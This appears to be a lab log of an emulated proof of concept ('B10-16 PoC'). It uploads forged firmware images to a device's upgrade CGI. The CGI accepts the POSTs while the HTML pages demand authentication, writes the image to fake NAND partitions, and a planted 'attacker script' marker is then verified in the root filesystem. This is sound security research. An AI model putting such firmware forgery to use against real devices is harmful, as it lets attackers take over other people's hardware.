@@ -1,0 +1,228 @@
+12:22:56 initramfs 97047552 bytes
+12:22:56 QEMU pid 545865 hostfwd {80: 50793, 8080: 37157}
+12:23:21 vendor httpd answers after 25.4s: True
+12:23:22 guest:
+netstat -lntp 2>/dev/null | grep -v '^Active'; ps | grep -E 'htt
+pd|XGUI|post' | grep -v grep
+Proto Recv-Q Send-Q Local Address           Foreign Address         State       PID/Program name    
+tcp        0      0 0.0.0.0:111             0.0.0.0:*               LISTEN      287/portmap
+tcp        0      0 :::8080                 :::*                    LISTEN      351/httpd
+  351 root       0:00 httpd -h /webroot -p 8080
+192.168.1.179 # echo ==RC_18292==$?
+==RC_18292==0
+
+12:23:22 01_get_html_upgrade_page.http HTTP/1.0 401 Unauthorized
+Content-type: text/html
+Date: Tue, 29 Dec 2026 04:23:22 GMT
+Connection: close
+WWW-Authenticate: Basic realm="Web Server Authentication" | b'<HTML><HEAD><TITLE>401 Unauthorized</TITLE></HEAD>\n<BODY><H1>401 Unauthorized</H1>\n\n</BODY></HTML>\n'
+12:23:22 01b_get_html_top_page.http HTTP/1.0 401 Unauthorized
+Content-type: text/html
+Date: Tue, 29 Dec 2026 04:23:22 GMT
+Connection: close
+WWW-Authenticate: Basic realm="Web Server Authentication" | b'<HTML><HEAD><TITLE>401 Unauthorized</TITLE></HEAD>\n<BODY><H1>401 Unauthorized</H1>\n\n</BODY></HTML>\n'
+12:23:22 garbage.bin: upload+CGI 0.0s
+12:23:22 02_post_cgi_garbage.http HTTP/1.0 200 OK
+Content-Type:text/html;charset=iso-8859-1
+
+<h2 id='heading'>
+Software Upgrade Failed - Invalid OTA file header
+</h2>
+ | b''
+12:23:28 vendor-inner.bin: upload+CGI 4.5s
+12:23:28 03_post_cgi_vendor_inner_image.http HTTP/1.0 200 OK
+Content-Type:text/html;charset=iso-8859-1
+
+<h2 id='heading'>
+Software Upgrade Failed - cannot read partition table...</h2>
+ | b''
+12:23:36 vendor.z: upload+CGI 5.4s
+12:23:36 03b_post_cgi_vendor_z_packet.http HTTP/1.0 200 OK
+Content-Type:text/html;charset=iso-8859-1
+
+<h2 id='heading'>
+Software Upgrade Failed - cannot read partition table...</h2>
+ | b''
+12:23:43 forged-inner.bin: upload+CGI 5.0s
+12:23:43 04_post_cgi_forged_inner_image.http HTTP/1.0 200 OK
+Content-Type:text/html;charset=iso-8859-1
+
+<h2 id='heading'>
+Software Upgrade Failed - cannot read partition table...</h2>
+ | b''
+12:23:49 forged.z: upload+CGI 4.6s
+12:23:49 04b_post_cgi_forged_z_packet.http HTTP/1.0 200 OK
+Content-Type:text/html;charset=iso-8859-1
+
+<h2 id='heading'>
+Software Upgrade Failed - cannot read partition table...</h2>
+ | b''
+12:23:56 forged-wrongpid.z: upload+CGI 4.7s
+12:23:56 04c_post_cgi_forged_z_wrong_pid.http HTTP/1.0 200 OK
+Content-Type:text/html;charset=iso-8859-1
+
+<h2 id='heading'>
+Software Upgrade Failed -PID not match (57575757)...
+</h2>
+ | b''
+12:24:08 flash.sh:
+/lab/flash.sh
+[LAB] flash.sh: file-backed fake NAND in /dev (tmpfs)
+2+0 records in
+2+0 records out
+262144 bytes (256.0KB) copied, 0.020174 seconds, 12.4MB/s
+2+0 records in
+2+0 records out
+262144 bytes (256.0KB) copied, 0.015149 seconds, 16.5MB/s
+16+0 records in
+16+0 records out
+2097152 bytes (2.0MB) copied, 0.153300 seconds, 13.0MB/s
+32+0 records in
+32+0 records out
+4194304 bytes (4.0MB) copied, 0.241473 seconds, 16.6MB/s
+32+0 records in
+32+0 records out
+4194304 bytes (4.0MB) copied, 0.247746 seconds, 16.1MB/s
+320+0 records in
+320+0 records out
+41943040 bytes (40.0MB) copied, 2.415393 seconds, 16.6MB/s
+-rw-r--r--    1 root     root           568 Dec 28 20:23 /dev/mtd0
+-rw-r--r--    1 root     root       2097152 Dec 28 20:23 /dev/mtd1
+-rw-r--r--    1 root     root       4194304 Dec 28 20:23 /dev/mtd2
+-rw-r--r--    1 root     root       4194304 Dec 28 20:23 /dev/mtd3
+-rw-r--r--    1 root     root      41943040 Dec 28 20:24 /dev/mtd4
+-rw-r--r--    1 root     root      41943040 Dec 28 20:24 /dev/mtd5
+-rw-r--r--    1 root     root        262144 Dec 28 20:23 /dev/mtd6
+-rw-r--r--    1 root     root        262144 Dec 28 20:23 /dev/mtd7
+  405 root       0:00 httpd -h /webroot -p 8080
+[LAB] flash.sh done: vendor httpd restarted with LD_PRELOAD=/lab/mtdfake.so
+192.168.1.179 # echo ==RC_19493==$?
+==RC_19493==0
+
+12:24:15 forged-inner.bin: upload+CGI 6.8s
+12:24:15 05_post_cgi_forged_inner_image_fakeflash.http HTTP/1.0 200 OK
+Content-Type:text/html;charset=iso-8859-1
+
+ota_GetCtrlBlock block at offset 0x0 is invalid crc=0xffffffff,summed crc=0xcfab8003
+ota_GetCtrlBlock Exhausted partition ctrl looking for good blocks
+<h2 id='heading'>
+Warning - cannot read valid control block...
+</h2>
+Erase block in ctrl partition at offset 0x0
+Write ctrl info into block at offset 0x0
+Erase block in ctrl partition at offset 0x20000
+Write ctrl info into block at offset 0x20000
+Erase block in ctrl partition at offset 0x40000
+Write ctrl info into block at offset 0x40000
+Erase block in ctrl partition at offset 0x60000
+Write ctrl info into block at offset 0x60000
+Erase block in ctrl partition at offset 0x80000
+Write ctrl info into block at offset 0x80000
+Erase block in ctrl partition at offset 0xa0000
+Write ctrl info into block at offset 0xa0000
+Erase block in ctrl partition at offset 0xc0000
+Write ctrl info into block at offset 0xc0000
+Erase block in ctrl partition at offset 0xe0000
+Write ctrl info into block at offset 0xe0000
+Erase block in ctrl partition at offset 0x100000
+Write ctrl info into block at offset 0x100000
+Erase block in ctrl partition at offset 0x120000
+Write ctrl info into block at offset 0x120000
+Erase block in ctrl partition at offset 0x140000
+Write ctrl info into block at offset 0x140000
+Erase block in ctrl partition at offset 0x160000
+Write ctrl info into block at offset 0x160000
+Erase block in ctrl partition at offset 0x180000
+Write ctrl info into block at offset 0x180000
+Erase block in ctrl partition at offset 0x1a0000
+Write ctrl info into block at offset 0x1a0000
+Erase block in ctrl partition at offset 0x1c0000
+Write ctrl info into block at offset 0x1c0000
+Erase block in ctrl partition at offset 0x1e0000
+Write ctrl info into block at offset 0x1e0000
+<p>
+flash_eraseall started for /dev/mtd3
+</p>
+<p>
+flash_eraseall done for /dev/mtd3
+</p>
+<p>
+flash_eraseall started for /dev/mtd5
+</p>
+<p>
+flash_eraseall done for /dev/mtd5
+</p>
+Erase block in ctrl partition at offset 0x0
+Write ctrl info into block at offset 0x0
+Erase block in ctrl partition at offset 0x20000
+Write ctrl info into block at offset 0x20000
+Erase block in ctrl partition at offset 0x40000
+Write ctrl info into block at offset 0x40000
+Erase block in ctrl partition at offset 0x60000
+Write ctrl info into block at offset 0x60000
+Erase block in ctrl partition at offset 0x80000
+Write ctrl info into block at offset 0x80000
+Erase block in ctrl partition at offset 0xa0000
+Write ctrl info into block at offset 0xa0000
+Erase block in ctrl partition at offset 0xc0000
+Write ctrl info into block at offset 0xc0000
+Erase block in ctrl partition at offset 0xe0000
+Write ctrl info into block at offset 0xe0000
+Erase block in ctrl partition at offset 0x100000
+Write ctrl info into block at offset 0x100000
+Erase block in ctrl partition at offset 0x120000
+Write ctrl info into block at offset 0x120000
+Erase block in ctrl partition at offset 0x140000
+Write ctrl info into block at offset 0x140000
+Erase block in ctrl partition at offset 0x160000
+Write ctrl info into block at offset 0x160000
+Erase block in ctrl partition at offset 0x180000
+Write ctrl info into block at offset 0x180000
+Erase block in ctrl partition at offset 0x1a0000
+Write ctrl info into block at offset 0x1a0000
+Erase block in ctrl partition at offset 0x1c0000
+Write ctrl info into block at offset 0x1c0000
+Erase block in ctrl partition at offset 0x1e0000
+Write ctrl info into block at offset 0x1e0000
+<p>
+Software Upgrade Successful. Please Reboot to Activate...</p>
+ | b''
+12:24:47 verify.sh:
+/lab/verify.sh
+==V_BEGIN==
+--- files standing in for the NAND partitions
+-rw-r--r--    1 root     root           568 Dec 28 20:23 /dev/mtd0
+-rw-r--r--    1 root     root       2097152 Dec 28 20:24 /dev/mtd1
+-rw-r--r--    1 root     root       4194304 Dec 28 20:23 /dev/mtd2
+-rw-r--r--    1 root     root       4194304 Dec 28 20:24 /dev/mtd3
+-rw-r--r--    1 root     root      41943040 Dec 28 20:24 /dev/mtd4
+-rw-r--r--    1 root     root      41943040 Dec 28 20:24 /dev/mtd5
+-rw-r--r--    1 root     root        262144 Dec 28 20:23 /dev/mtd6
+-rw-r--r--    1 root     root        262144 Dec 28 20:23 /dev/mtd7
+--- partitions that are no longer blank (non-0xFF bytes)
+mtd1: 159744
+mtd2: 0
+mtd3: 2688438
+mtd4: 0
+mtd5: 35403290
+mtd6: 0
+mtd7: 0
+--- MD-5 of the written partitions (busybox md5sum)
+056db61cb39a5632df24d13f268264e8  /dev/mtd3
+79c556ee3991e898584c57449c4ba0a7  /dev/mtd5
+--- attacker marker inside the root1 (target bank) partition
+1
+echo "[B10-16 PoC] attacker script runs as uid=$(id -u)"
+--- first bytes written: k1 (zImage code) and root1 (UBI# magic)
+ 00 00 a0 e1 00 00 a0 e1
+ 55 42 49 23
+--- byte comparison of root1 with the uploaded rootfs payload (UBI PEB = 0x20000, EC header = first 64 B)
+differing bytes: 1477   differing bytes outside the EC headers: 0
+cmp: EOF on /lab/forged-root.bin
+==V_END==
+192.168.1.179 # echo ==RC_35853==$?
+==RC_35853==0
+
+12:24:47 QEMU exit 0
+12:24:47 leftover QEMU processes of this job: none
+12:24:47 done in 110.7s
